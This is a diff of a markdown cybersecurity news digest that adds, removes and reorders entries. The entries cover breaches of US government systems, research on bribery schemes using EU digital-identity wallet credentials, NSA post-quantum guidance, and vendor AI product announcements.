 ### [Should you worry about AI cracking the encryption on your bank account? Here’s what to know.](https://www.guidepointsecurity.com/newsroom/should-you-worry-about-ai-cracking-the-encryption-on-your-bank-account-heres-what-to-know/)
 2026-12-04 · GuidePoint Security Newsroom · GuidePoint Security
 
@@ -94517,6 +92872,13 @@ This extra layer of protection verifies agent identities against Google’s Agen
 
 Image credits: Julia Perova / Vladimka production / Shutterstock.com
 
+### [CrowdStrike to Participate in Upcoming Investor Conferences](https://ir.crowdstrike.com/news-releases/news-release-details/crowdstrike-participate-upcoming-investor-conferences-8)
+2026-11-25 · CrowdStrike IR News · CrowdStrike
+
+> (NASDAQ: CRWD) today announced that it is scheduled to present at the following investor conferences: UBS Global Technology and AI Conference Location: Scottsdale, AZ Date:...
+
+AUSTIN, Texas --(BUSINESS WIRE)--Nov. 25, 2026-- CrowdStrike Holdings, Inc. (NASDAQ: CRWD) today announced that it is scheduled to present at the following investor conferences: UBS Global Technology and AI Conference Location: Scottsdale, AZ Date: Wednesday, December 2, 2026 Presentation Time:
+
 ### [From vision to reality: agentic AI at Cisco Live Melbourne](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m11/from-vision-to-reality-agentic-ai-at-cisco-live-melbourne.html?source=rss)
 2026-11-25 · Cisco Newsroom · Cisco Security
 
@@ -94565,13 +92927,6 @@ What excites me most over the next 12 months is that engineers are going to have
 Think about the traditional engineering lifecycle. I started my career as a TAC engineer, so I know this firsthand. We spent hours manually configuring equipment, troubleshooting issues, and working through complex problems. Sometimes we'd make a configuration mistake, and when a customer's network was down, we'd be waiting hours for them to email us the logs so we could even start troubleshooting. Researching complex interoperability across multi-vendor environments, digging through thousands of log lines, and validating compliance architectures could take days or even weeks of manual effort. I've lived that reality, and that's what makes the change we're seeing today so significant.
 
 Over the next 12 months, as Agentic Operations move from sandbox pilots into live production, engineers will spend far less time on that manual effort. Autonomous agents will handle telemetry aggregation, diagnostics, and baseline verification in seconds, freeing engineers to focus on what really matters: solving complex problems, applying engineering judgment and delivering better outcomes for customers.
-
-### [CrowdStrike to Participate in Upcoming Investor Conferences](https://ir.crowdstrike.com/news-releases/news-release-details/crowdstrike-participate-upcoming-investor-conferences-8)
-2026-11-25 · CrowdStrike IR News · CrowdStrike
-
-> (NASDAQ: CRWD) today announced that it is scheduled to present at the following investor conferences: UBS Global Technology and AI Conference Location: Scottsdale, AZ Date:...
-
-AUSTIN, Texas --(BUSINESS WIRE)--Nov. 25, 2026-- CrowdStrike Holdings, Inc. (NASDAQ: CRWD) today announced that it is scheduled to present at the following investor conferences: UBS Global Technology and AI Conference Location: Scottsdale, AZ Date: Wednesday, December 2, 2026 Presentation Time:
 
 ### [Global Private Equity Operating Partner and Value Creation Study](https://news.google.com/rss/articles/CBMiVkFVX3lxTE9nc3JjY3g2MUhLaGRURXhJUktCcTQ1MHh4amhheFgzMmxzNHBXSE81UllZSUc3WGxQYTF5WkJwWl9CX3ZuOWxZdFBHY1U2aFpqVzkybW9B?oc=5)
 2026-11-25 · Google News: EY · Microsoft Security
@@ -94852,7 +93207,42 @@ Like what you heard? Be sure to subscribe to our free Signals and Space Briefing
 T-Minus: Space-Cyber Briefing is a production of N2K CyberWire. ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠N2K⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ is your nexus for discovery and connection for people, technology, and ideas shaping the future of secure innovation. Learn how at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
 
 
-## Policy, Legal & Compliance (70)
+## Policy, Legal & Compliance (69)
+### [Digital identity bribery is possible with EU wallet credentials, researchers show](https://www.helpnetsecurity.com/2026/12/14/digital-identity-bribery-eu-wallet-credentials/)
+2026-12-14 · Help Net Security
+
+> Researchers built four working attacks to demonstrate it, each pairing a signed record with a smart contract or a sealed piece of hardware that holds the money, checks the...
+
+Signed credentials from digital identity systems like the EU Digital Identity Wallet can be turned into proof for automated bribes. Researchers built four working attacks to demonstrate it, each pairing a signed record with a smart contract or a sealed piece of hardware that holds the money, checks the evidence and pays out without either party trusting the other.
+
+The people exposed are wallet holders, along with the services that collect their data. EU member states must make the wallets available to citizens and residents, and several U.S. states already issue mobile driver’s licenses with signed attributes.
+
+The evidence is the product
+
+All four attacks run on evidence the system hands out anyway. A government signs your credential so a website will believe it, and a stranger’s smart contract can check that same signature just as easily. Smart contracts, programs on a blockchain that release funds when a condition is met, and trusted execution environments, sealed processor areas built to keep even the administrator out, replace the middleman who once held the cash. Other researchers showed contracts paying for illicit acts back in 2016, and the authors credit that work.
+
+Four ways to buy an action
+
+In the first, a contract stores a target’s name and birth date and pays the first service that submits a government-signed credential revealing that person’s address. The EU requires wallet credentials to be bound to the holder’s device, which blocks replayed presentations. The contract only needs the issuer’s signature, so the binding check does not stop the payout.
+
+The second targets Austria’s citizens’ initiatives. An initiative with 100,000 signatures must go before the National Council, and under the fee schedule reported in 2024 its organizers received €17,107.50, five times the €3,421.50 they paid in fees. Each online supporter receives a receipt signed by the Interior Ministry, and the contract pays per receipt. At exactly 100,000 signatures, that payout works out to about 14 cents per signature after fees. The researchers’ contract uses about 12.77 million units of gas, Ethereum’s measure of computing work, to check each claim.
+
+In the third, a patient escrows a payment in secure hardware for a doctor who writes a requested e-prescription. The patient then uses TLSNotary, a tool that lets an outsider verify what a website returned, to prove the prescription sits in the national database. If the patient never submits that proof, the patient’s deposit is burned along with the payment, which gives the patient a reason to follow through. The proof itself names the doctor who wrote the prescription.
+
+The fourth invites the paper’s IEEE S&P 2027 reviewers into a working version of the protocol. Accept or reject, they receive the same zero-value NFT.
+
+What to check if you run a wallet service
+
+If your service accepts wallet credentials, look at what you store, because a signed presentation sitting in your logs is the thing a briber would pay for. The authors want issuers to hand out publicly verifiable records, such as signed receipts, only where a service requires them.
+
+Device binding stops copying. It does not stop the phone’s owner from cooperating with a briber.
+
+Unlinkability, which keeps each presentation of a credential from being tied to the others, also hides anyone selling credentials. The authors suggest pairing it with rate limits on how many unlinkable tokens each user gets per period.
+
+For the personal-data case, their fix is deniability. With designated-verifier credentials, only the intended service can check a presentation, and that service could forge one itself, so its proof is worthless to a briber, provided the service has kept the ability to forge. The authors concede that a generic technical fix appears out of reach. They sent the submission version to the EUDI Wallet security team, Austria’s Federal Computing Centre and NCSC-Hungary.
+
+The Austrian Interior Ministry could drop the signature on support receipts, and the authors see no technical need for it. Without it, the initiative contract has no evidence to pay against.
+
 ### [Court of Appeals for the Ninth Circuit Lowers the Article III Hurdle for Certain Data-Breach Plaintiffs, but Defenses Remain](https://databreaches.net/2026/12/12/court-of-appeals-for-the-ninth-circuit-lowers-the-article-iii-hurdle-for-certain-data-breach-plaintiffs-but-defenses-remain/)
 2026-12-12 · Databreaches.net
 
@@ -95097,57 +93487,6 @@ Authorities in Ukraine conducted 66 simultaneous searches across multiple region
 Ukraine’s Prosecutor General’s Office says the Chaos group has at least 27 members in Ukraine, Kazakhstan, Russia, and other countries, and that more than 60 individuals are associated with the Chaos operations.
 
 German police have linked the ransomware gang to attacks on more than 670 victims worldwide, estimating it has made ransom demands of more than $500 million and has caused over $370 million in damages.
-
-### [Hackers reportedly breach US Cyber Command, target Pentagon](https://www.bleepingcomputer.com/news/security/hackers-reportedly-breach-us-cyber-command-target-pentagon/)
-2026-12-11 · Bleeping Computer
-
-> Unknown attackers recently breached the US Cyber Command (USCYBERCOM), which coordinates US military cyberspace operations and defends Department of Defense networks
-
-Unknown attackers recently breached the US Cyber Command (USCYBERCOM), which coordinates US military cyberspace operations and defends Department of Defense networks.
-
-According to sources familiar with the incident cited by NBC News, the threat actors gained access to two internal USCYBERCOM networks.
-
-While it's unclear whether the Cyber Command breach has caused any damage or disruptions, the Department of Defense has also stopped software development work in response to a separate attack targeting the Pentagon's software supply chain.
-
-"As the department continually develops and executes plans to upgrade our systems, we are currently instituting planned, highly coordinated upgrades to modernize and strengthen different Department of War unclassified information networks," a Defense Department spokesperson told the NBC.
-
-"These planned temporary downtimes of some systems have no impact on critical mission capabilities, core operational platforms, and classified communications networks. The department and all of our functions remain mission-capable and fully operational."
-
-BleepingComputer reached out to USCYBERCOM and the Department of Defense with questions about the incident, but a response was not immediately available.
-
-US federal systems under attack
-
-This USCYBERCOM intrusion is part of a broader wave of cyberattacks targeting US military, intelligence, and law enforcement in recent months.
-
-In late November, threat actors using the ARTEX AI-powered penetration testing framework hacked an OSINT (open-source intelligence) analysis system at the US Central Intelligence Agency (CIA), also affecting the National Geospatial-Intelligence Agency and the Office of the Director of National Intelligence (ODNI).
-
-Hours after the CIA breach was reported, the US Financial Crimes Enforcement Network (FinCEN), the Treasury Department's financial crimes unit, also took some systems offline and said that it was investigating a cybersecurity incident involving unauthorized access.
-
-Hackers have also breached the FBI's National Crime Information Center (NCIC), but it is unclear how they gained access, when the breach occurred, or whether they stole any data from the compromised systems.
-
-One week later, Reuters reported that unknown attackers also hacked the US Air Force's Cloud One cloud computing platform, potentially exposing sensitive personnel, logistics, and tactical data.
-
-Earlier this week, NBC News also reported that a US State Department payment system handling overseas payments for American diplomats had been shut down after a November breach.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Hackers reportedly breached CIA intelligence analysis system
-
-NRG Energy discloses data breach exposing customer information
-
-US Air Force cloud platform reportedly hacked in latest federal breach
-
-Autonomous AI agents tried to hack US, Canadian government websites
-
-Texas, Maryland confirm cyber incidents as unemployment sites go dark
 
 ### [Updated joint guidance on careful adoption of agentic AI services](https://www.cyber.gov.au/news/updated-joint-guidance-on-careful-adoption-of-agentic-ai-services)
 2026-12-11 · Australian ACSC
@@ -96236,6 +94575,9 @@ Initial Release Date: 2026-12-08
 
 ### [Access Reviews Are Compliance Theater; Here's What Actually Reduces Risk](https://www.darkreading.com/cybersecurity-operations/access-reviews-are-compliance-theater-what-reduces-risk)
 2026-12-07 · Dark Reading · Secureworks
+
+### [From compliance to confidence: Why cyber governance is becoming a growth imperative for CEOs in India](https://news.google.com/rss/articles/CBMi2gFBVV95cUxQM3RtTEwwUTVBaWc2V081SHJneDlQZ08wVFRub09XaFRlQjNIdURIcVFmQ0pzdGVHdThCcjAzT1gtU211M3J0Q0pNczdBbVZTc01NZ3h6blA1aHUzVVprT1NPeDFNYU13ZnBPejUxQlM5UHphRk5ieUVMU2ZVVzJGQ2djVzdvbzNYZ1I5VFBRMlQ0RDFEVDhTck5wNEFPVVlzaFhXblNSTkx6X2xjYlkzQkdkbTNWbEQ0YnVBemNScGdMbS1JMl9vU2w2cW5NWHBfSjBOeGZENXE2Zw?oc=5)
+2026-12-07 · Google News: KPMG · KPMG
 
 ### [Advancing International Cooperation Against AI-Enabled Crime at the INTERPOL General Assembly](https://feeds.fortinet.com/~/976134080/0/fortinet/blogs~Advancing-International-Cooperation-Against-AIEnabled-Crime-at-the-INTERPOL-General-Assembly)
 2026-12-07 · Fortinet Blog · Fortinet
@@ -97820,13 +96162,6 @@ Witness inline, runtime controls end the attack
 Enter the AI Attack Lab
 
 The post ARTEX is being used by attackers: What the FBI alert means for your Identity Security appeared first on Silverfort.
-
-### [NSA pushes post-quantum cryptography, but quantum computers not the cause](https://www.theregister.com/security/2026/12/02/nsa-pushes-post-quantum-cryptography-but-quantum-computers-not-the-cause/5314095)
-2026-12-02 · The Register Security
-
-> According to Anthropic, its unreleased Claude models helped develop a theoretical quantum attack on mathematical problems underpinning a couple of post-quantum cryptography...
-
-For years, we've been hearing that powerful quantum computers could make much of today's public-key cryptography obsolete. Now, the US National Security Agency would like to inform you that, given recent AI advances, efforts to adopt post-quantum cryptography (PQC) need to accelerate "immediately." The NSA made the request in a cybersecurity advisory published on Wednesday. While quantum researchers are still wrestling with persistent error correction challenges, AI developers are making advances in cryptographic research that have given the agency another reason to hurry. “Frontier [A]I companies have engaged with the U.S. government to responsibly disclose recent discoveries that impact the security of some cryptographic systems currently in use,” the NSA said. “This threat, alongside the existing concerns about quantum computing, presents a significant threat to cryptographic systems protecting sensitive information.” In other words, yes, quantum computing is still a concern, but advances in AI-assisted cryptanalysis are adding to the urgency. The agency is calling on national security system owners and operators to “prioritize implementation of Commercial National Security Algorithm Suite 2.0 (CNSA 2.0), identify quantum-vulnerable cryptographic dependencies and establish modernization plans.” The advisory comes mere days after Anthropic disclosed cryptographic research that, while posing no immediate practical threat, suggests AI could accelerate advances in cryptanalysis. According to Anthropic, its unreleased Claude models helped develop a theoretical quantum attack on mathematical problems underpinning a couple of post-quantum cryptography standards. “The results do not have practical, real-world consequences for today’s security systems,” Anthropic said of its research. The NSA seems aware of that fact, but it’s not taking chances. In a joint statement published on Wednesday with the Office of the National Cyber Director and CISA, the NSA said that frontier model mathematical capabilities are still a huge concern. “The latest generation of [A]I models—so-called ‘frontier’ models—developed by U.S. companies has demonstrated the capability to solve some of the most complex and previously unsolved problems in the field of mathematics,” the trio said in their joint statement. “These problem-solving capabilities have real implications for the digital security systems … that secure our communications systems and other digital infrastructure.” Quantum computers are not mentioned as a threat anywhere in the joint statement, but accelerating the US transition to PQC is. Quantum computing has been moving along, mind you, with some experts putting the technology solidly into the "not if but when" category, but quantum folks are still trying to correct persistent errors and scale up their systems, much less break widely used public-key cryptography. Meanwhile, AI-assisted cryptanalysis is making progress, and it's happening fast enough for the NSA to try to light a fire under everyone's butts. “Our current assessment, in consultation with these technology companies, is that recent [A]I advances do not present an immediate and widespread threat to … cryptography,” the trio said in the joint statement. Rapid evolution of AI capabilities, the NSA adds, means people have to get moving. “It is incumbent upon industry and the government to work together to expeditiously upgrade our digital infrastructure and cybersecurity capabilities,” the trio added – with advances in AI, mind you, giving Uncle Sam another reason to prepare for the quantum era. Huntress cybersecurity advisor Bryson Byrd says that it’s a welcome bit of foresight from a federal agency on a problem that’ll be there either way. “The public discussion around Anthropic’s recent post-quantum cryptography research has generated significant concern, but the paper does not mean encryption will break overnight,” Byrd said in a statement to The Register. “It does reinforce why preparation matters, and these government steps are a move in the right direction.” What remains an open ended question, Byrd added, is whether the feds can move fast enough to keep up with the AI frontier. ®
 
 ### [The Saudi and UAE 2027 Cyber Compliance Calendar: NCA, SAMA, UAE IAS](https://cyble.com/blog/saudi-and-uae-cyber-compliance-2027/)
 2026-12-02 · Cyble
@@ -100037,9 +98372,6 @@ The teen responsible was also linked to a series of extortion attacks on Nvidia,
 
 In June this year, it was revealed that scammers had registered a number of fake sites falsely claiming to offer early access to GTA 6 in return for crypto payments.
 
-### [Pentagon elevates AI as a ‘fundamental requirement’ for cybersecurity staff training](https://news.google.com/rss/articles/CBMiiwFBVV95cUxPc3pJdmFiSi1ib0tuclBfdGNwdjE2TGI2TkZmUFczV1FDLXNMYkV3eS1icE80UjBoVzVPMmNDVVN3SEp6R01iUHBOd2dkWC1HbTNpenA4NjRUNFFGNVJMSl83NnlnTTl4bjF0emM3TG9oSi1PR25GTFptZHI4RHdTbEVQdkQwckFMTGg0?oc=5)
-2026-11-17 · Google News: WWT · WWT
-
 ### [Strengthening NATO and allied cyber defenses with AI](https://openai.com/index/strengthening-nato-allied-cyber-defences-ai)
 2026-11-17 · OpenAI Blog
 
@@ -100146,7 +98478,7 @@ Investigating suspected unauthorized access promptly and taking appropriate acti
 2026-11-16 · Google News: EY · EY
 
 
-## Product & Roadmap (72)
+## Product & Roadmap (70)
 ### [Rubrik expands Project Hourglass with Code Guardian for AI security](https://news.google.com/rss/articles/CBMitgFBVV95cUxOTXhBYWt5MVBrbEhEMzUyc0dxeVg4WnY5VDdqbmd0TVJUYjR2RmFLTy1zV2J0aExKaHJJVENpU0dhNGpmd3Q3bzgtYnBsMHFUYkt3cl9BSVk5RzdsT2RVZlF3MktUT05wZzhORVAwS1VpcXU2OW5NcXRrSHhnYmdpcXdhX3ZVazJha0JTNG9RdVREUk1mXy1TZTNjWnA3TktHWjl0UnhEZnJvSkZyNGlfYUZYUHpPUQ?oc=5)
 2026-12-12 · Google News: WWT · Rubrik
 
@@ -100492,9 +98824,6 @@ Kartik is a Senior Technical Program Manager in AWS Security, leading programs t
 
 ### [Transitioning to post-quantum cryptography: A practical roadmap for organizations](https://news.google.com/rss/articles/CBMi0AFBVV95cUxNZGkzc0lOV1dEZlJCbS1uUkY2NlM4NGRLU0hwYVV1NDJCVzExN2haSks4SmNvU0NlMlNUUUtNcTVtTWpTbVNTMGtlS01nSGVUdU9hUThfejhzUjBndGZ2RTRRTlpCNk5BT1BWSUxYWWNmQmczLUt2OGI4RWNWV1hrLUt6c3RoVVBHUjh4NzFqOERFSDdLS1RZZHpXVVRDeXVqQmlEWFhXY3VXLXJxVE1SaW1pZ3RlaHFjMmJJaTBoWnhDMjRjWEV0cXNUQllWTlh3?oc=5)
 2026-12-10 · Google News: KPMG · KPMG
-
-### [NRF Launches Trusted Agentic Commerce Initiative to Promote Responsible Innovation](https://news.google.com/rss/articles/CBMixAFBVV95cUxOSHpHbkpSQzdjSDNMZDBfckRMcDUyOHVEQmdMaExYQzM0YkhiS3U4emx1dGdLTF9QODZpZGVBbEpyN01BamVKcDhubmxKYjVXdlgzQlo1QzNIcjRPMTAxbnhjdjRKQk5YcmdTTEtwY3pXb09kajVhb21MWVBwSE5ZSHd2cHQyU0Y3SkI4SkttR2IxekNpZkc4dlQ4VHZzcjVmY0hlX3RobzlPTkJ6WUZGWmdFbzliQVdzZUlTN2RNdVFSWlph?oc=5)
-2026-12-10 · Google News: PwC · PwC
 
 ### [Introducing Cloud Workload Security: A policy check before cloud changes](https://blog.cloudflare.com/introducing-cloud-workload-security/)
 2026-12-10 · Cloudflare Blog · Cloudflare
@@ -102397,49 +100726,6 @@ Developers like teachers, students, and hobbyists who wish to distribute apps to
 
 Millennium, a global alternative investment firm, is deepening its collaboration with OpenAI through a multiyear agreement to expand access to ChatGPT, Codex and OpenAI expertise. The agreement arrives amid accelerating adoption of OpenAI models like GPT‑6 Astra and GPT‑6.2 Sol among financial institutions, banks, and hedge funds.
 
-### [Claude Tag is now generally available in Slack](https://claude.com/resources/articles/claude-tag-generally-available-in-slack)
-2026-12-08 · Claude Blog · Anthropic
-
-> Claude Tag is now generally available in Slack, so you can tag @Claude in a thread and hand it work where your team already chats
-
-Claude Tag is now generally available in Slack, so you can tag @Claude in a thread and hand it work where your team already chats.
-
-When you invite Claude to a channel, it can understand conversations and threads, so it can jump in or take on work without needing anyone to explain the larger context. Claude participates like another member of the team and adapts as new messages come in, so your team can steer it together or it can pick up where somebody left off.
-
-Today, more than 20,000 organizations in over 100 countries use Claude Tag each week, and they have new capabilities and admin controls we've added since its initial beta (opens in new tab) release in June. Users can let Claude use their personal connectors (opens in new tab) for their own requests and add it to group DMs. Admins can now turn Claude Tag on in Slack Connect channels (opens in new tab). On Enterprise, admins also get delegated administration and the Claude Tag API (opens in new tab), in beta, to manage Claude Tag and its access.
-
-What teams get done in a thread
-
-Claude decides when to step in based on the channel's recent messages, its memory, and the instructions your team gives it. It keeps notes for each channel that members can correct, so over time it builds up context on how your team works and draws on it to decide whether to join in untagged (opens in new tab). To turn that off, set the channel to Only when @-mentioned.
-
-With specific instructions, given simply by talking to it, Claude can take on more behaviors and roles unique to your organization. An engineering team with GitHub connected can report a bug and get a draft pull request back (opens in new tab). With a warehouse like Snowflake connected, anyone in the channel can ask a data question in plain language and get a query and a chart (opens in new tab), the way our own teams do.
-
-Many teams have set up Claude to be their first responders for triaging and investigating on-call alerts, bug reports, and support requests. About four in five of its incident investigations start without anyone tagging it.
-
-Once you set it up to watch your alerts (opens in new tab), Claude can investigate with the tools you’ve connected, and when it picks up an alert it typically replies in under a minute.
-
-“Our teams are using Claude Tag to move from a production alert in Slack to investigation, a pull request, human review, and ultimately resolution,” said Alex Devkar, SVP of Engineering and Analytics at Carvana. Alert volume in its retail science channel dropped 56% (opens in new tab) as Claude helped teams address recurring root causes rather than clear the same alerts over and over.
-
-When roughly 44 tests on one of our own new services at Anthropic stopped running, Claude traced it to a feature flag (opens in new tab) turned on that morning and confirmed the error rate was back to baseline once the team reverted it.
-
-Roll it out with control and visibility
-
-Claude starts with no access of its own to your external systems, and admins choose which channels share each connector they add. The first credential saved for a service on the connectors tab applies across all of Slack. Each member can also connect their own accounts, like a calendar, drive, or a CRM, so Claude can do more for them. Claude can be set up to work in channels under its own service accounts (opens in new tab) that show in each tool's audit log, and anything it does with a member's own connectors is recorded under that member's name.
-
-Anthropic-hosted channel sessions run in a sandbox, and the credentials admins add aren't placed in it. By default, Claude can search public channels it isn't in. An Owner can limit that search access, and search doesn't include private channels.
-
-Anyone in the paired workspace can tag Claude until an Owner limits it (opens in new tab), and it stays off in guest and Slack Connect channels until an admin turns it on. A permission checker in channels can also flag or stop an action Claude is about to take.
-
-Adding Claude to Slack has no per-seat charge, and work in channels and group DMs bills by usage under spend limits (opens in new tab) where available. One-to-one DMs from a connected account bill to that person's seat, outside those limits.
-
-Getting started
-
-Claude Tag is available on Team and Enterprise plans. An Owner sets up Claude Tag and turns it on (opens in new tab) by pairing your workspace and setting a spend limit. Team plans buy usage credits first.
-
-Claude Tag isn't available to organizations with zero data retention, customer-managed encryption keys, or the HIPAA configuration for Claude Code and Cowork, and it doesn't support data residency. It isn't covered by the BAA, so it's only for work that doesn't involve protected health information. The Help Center (opens in new tab) and security and data docs (opens in new tab) cover the details.
-
-Start with a busy triage or on-call channel: add Claude there and tag it on the next request.
-
 ### [Same Playbooks, Greater Scale: Introducing the Insikt Group Agent](https://www.recordedfuture.com/blog/insikt-group-agent)
 2026-12-08 · Recorded Future · Recorded Future
 
@@ -102555,6 +100841,49 @@ The AI framework lists cover ARTEX, CyberStrikeAI, PentAGI, and others, and new 
 Each entry carries the details that assist an analyst to decide what to do next:
 
 Figure 1: Fields in each entry of the Agentic Offensive Framework Risk Lists
+
+### [Claude Tag is now generally available in Slack](https://claude.com/resources/articles/claude-tag-generally-available-in-slack)
+2026-12-08 · Claude Blog · Anthropic
+
+> Claude Tag is now generally available in Slack, so you can tag @Claude in a thread and hand it work where your team already chats
+
+Claude Tag is now generally available in Slack, so you can tag @Claude in a thread and hand it work where your team already chats.
+
+When you invite Claude to a channel, it can understand conversations and threads, so it can jump in or take on work without needing anyone to explain the larger context. Claude participates like another member of the team and adapts as new messages come in, so your team can steer it together or it can pick up where somebody left off.
+
+Today, more than 20,000 organizations in over 100 countries use Claude Tag each week, and they have new capabilities and admin controls we've added since its initial beta (opens in new tab) release in June. Users can let Claude use their personal connectors (opens in new tab) for their own requests and add it to group DMs. Admins can now turn Claude Tag on in Slack Connect channels (opens in new tab). On Enterprise, admins also get delegated administration and the Claude Tag API (opens in new tab), in beta, to manage Claude Tag and its access.
+
+What teams get done in a thread
+
+Claude decides when to step in based on the channel's recent messages, its memory, and the instructions your team gives it. It keeps notes for each channel that members can correct, so over time it builds up context on how your team works and draws on it to decide whether to join in untagged (opens in new tab). To turn that off, set the channel to Only when @-mentioned.
+
+With specific instructions, given simply by talking to it, Claude can take on more behaviors and roles unique to your organization. An engineering team with GitHub connected can report a bug and get a draft pull request back (opens in new tab). With a warehouse like Snowflake connected, anyone in the channel can ask a data question in plain language and get a query and a chart (opens in new tab), the way our own teams do.
+
+Many teams have set up Claude to be their first responders for triaging and investigating on-call alerts, bug reports, and support requests. About four in five of its incident investigations start without anyone tagging it.
+
+Once you set it up to watch your alerts (opens in new tab), Claude can investigate with the tools you’ve connected, and when it picks up an alert it typically replies in under a minute.
+
+“Our teams are using Claude Tag to move from a production alert in Slack to investigation, a pull request, human review, and ultimately resolution,” said Alex Devkar, SVP of Engineering and Analytics at Carvana. Alert volume in its retail science channel dropped 56% (opens in new tab) as Claude helped teams address recurring root causes rather than clear the same alerts over and over.
+
+When roughly 44 tests on one of our own new services at Anthropic stopped running, Claude traced it to a feature flag (opens in new tab) turned on that morning and confirmed the error rate was back to baseline once the team reverted it.
+
+Roll it out with control and visibility
+
+Claude starts with no access of its own to your external systems, and admins choose which channels share each connector they add. The first credential saved for a service on the connectors tab applies across all of Slack. Each member can also connect their own accounts, like a calendar, drive, or a CRM, so Claude can do more for them. Claude can be set up to work in channels under its own service accounts (opens in new tab) that show in each tool's audit log, and anything it does with a member's own connectors is recorded under that member's name.
+
+Anthropic-hosted channel sessions run in a sandbox, and the credentials admins add aren't placed in it. By default, Claude can search public channels it isn't in. An Owner can limit that search access, and search doesn't include private channels.
+
+Anyone in the paired workspace can tag Claude until an Owner limits it (opens in new tab), and it stays off in guest and Slack Connect channels until an admin turns it on. A permission checker in channels can also flag or stop an action Claude is about to take.
+
+Adding Claude to Slack has no per-seat charge, and work in channels and group DMs bills by usage under spend limits (opens in new tab) where available. One-to-one DMs from a connected account bill to that person's seat, outside those limits.
+
+Getting started
+
+Claude Tag is available on Team and Enterprise plans. An Owner sets up Claude Tag and turns it on (opens in new tab) by pairing your workspace and setting a spend limit. Team plans buy usage credits first.
+
+Claude Tag isn't available to organizations with zero data retention, customer-managed encryption keys, or the HIPAA configuration for Claude Code and Cowork, and it doesn't support data residency. It isn't covered by the BAA, so it's only for work that doesn't involve protected health information. The Help Center (opens in new tab) and security and data docs (opens in new tab) cover the details.
+
+Start with a busy triage or on-call channel: add Claude there and tag it on the next request.
 
 ### [Introducing Splunk SecOps on AWS: Agentic SecOps, built for AWS](https://aws.amazon.com/blogs/security/introducing-splunk-secops-on-aws-agentic-secops-built-for-aws/)
 2026-12-07 · AWS Security Blog · Splunk
@@ -103049,9 +101378,6 @@ Respond at attack speed with trusted autonomy
 Attackers are already moving at machine speed inside the cloud control plane. Wiz Cloud Remediation, paired with Green Agent and Wiz Workflows, gives security teams the speed to break attack paths just as fast, while keeping permissions, approvals, and execution inside their own cloud.
 
 Wiz Cloud Remediation is generally available today across all major clouds. Check out the documentation (login required) to get started, or request a demo.
-
-### [3M Expands Collaboration With AWS To Scale Enterprise AI](https://news.google.com/rss/articles/CBMihwFBVV95cUxPQUViNlE4YmdGSDQ2OExqOEhSWVF4Y3NFSmsxUmttVl9oQzV6cGJMQm9fTnc5S1k1Z2pBQzlnTVVGZXREcGJGMFlxMm5HUjhmcXdZbGRGbXI0UzVCdDctVjB3Z1FMNnBjSnVzeUlzdUtjRkp5X0NPV1V1THNhNGdESFZKSHZzYzA?oc=5)
-2026-12-04 · Google News: NCC Group · NCC Group
 
 ### [AWS Announces New Continuum Capabilities to Boost AI Security](https://www.darkreading.com/cloud-security/aws-ai-agent-security-features-re-invent)
 2026-12-03 · Dark Reading
@@ -103667,6 +101993,9 @@ From there, security and IT teams can strategize a phased rollout by team or ris
 
 The Wiz Workstation Sensor is available today in Public Preview for Windows and macOS. Check out the documentation to start a rollout with your existing MDM, or request a live demo to see how Wiz protects agentic endpoints from laptop to production.
 
+### [TrendAI™ Announces TrendAI™ 2027 Security Forecast at AWS re:Invent 2026](https://newsroom.trendmicro.com/2026-11-30-TrendAI-TM-Announces-TrendAI-TM-2027-Security-Forecast-at-AWS-re-Invent-2026)
+2026-11-30 · Trend Micro Newsroom · TrendAI
+
 ### [Cisco Launches Security Operations Solution with AWS for the Agentic Era](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m11/cisco-launches-security-operations-solution-with-aws-for-the-agentic-era.html?source=rss)
 2026-11-30 · Cisco Newsroom · Cisco Security
 
@@ -103729,9 +102058,6 @@ About Cisco
 Cisco (NASDAQ: CSCO) is the worldwide technology leader that is revolutionizing the way organizations connect and protect in the AI era. For more than 40 years, Cisco has securely connected the world. With its industry leading AI-powered solutions and services, Cisco enables its customers, partners and communities to unlock innovation, enhance productivity and strengthen digital resilience. With purpose at its core, Cisco remains committed to creating a more connected and inclusive future for all. Discover more on The Newsroom and follow us on X at @Cisco.
 
 Cisco and the Cisco logo are trademarks or registered trademarks of Cisco and/or its affiliates in the U.S. and other countries. A listing of Cisco’s trademarks can be found at http://www.cisco.com/go/trademarks. Third-party trademarks mentioned are the property of their respective owners. The use of the word ‘partner’ does not imply a partnership relationship between Cisco and any other company.
-
-### [TrendAI™ Announces TrendAI™ 2027 Security Forecast at AWS re:Invent 2026](https://newsroom.trendmicro.com/2026-11-30-TrendAI-TM-Announces-TrendAI-TM-2027-Security-Forecast-at-AWS-re-Invent-2026)
-2026-11-30 · Trend Micro Newsroom · TrendAI
 
 ### [CrowdStrike Cloud Security Surpasses $1 Billion Ending ARR, Introduces New Innovations to Secure AI Across the Cloud](https://ir.crowdstrike.com/news-releases/news-release-details/crowdstrike-cloud-security-surpasses-1-billion-ending-arr)
 2026-11-30 · CrowdStrike IR News · CrowdStrike
@@ -104576,11 +102902,11 @@ Yes. Database Identities discovers service accounts, service principals, and sha
 ### [EY US introduces Assurance Forward Deployed Engineers](https://news.google.com/rss/articles/CBMimwFBVV95cUxQMjFCZHZtVGhMRU5PYXFUQ0RwRUJsYk5Lb1ZCVDR3YnhCSzlyTVFpWUg5T2FlbkhJamJOUS1PMHFTRkVUTlByY2U0S3l6RE5hU1RtdE8tUzJ3ay1OWG82MGM4TVZiZlBhRmJHdFVDZ3lnNkFiV2NjZE1JMlE2UEg0WS1UUXU2WUFzaGZSMGwzNXQwWktGbEszeW5COA?oc=5)
 2026-11-19 · Google News: EY · EY
 
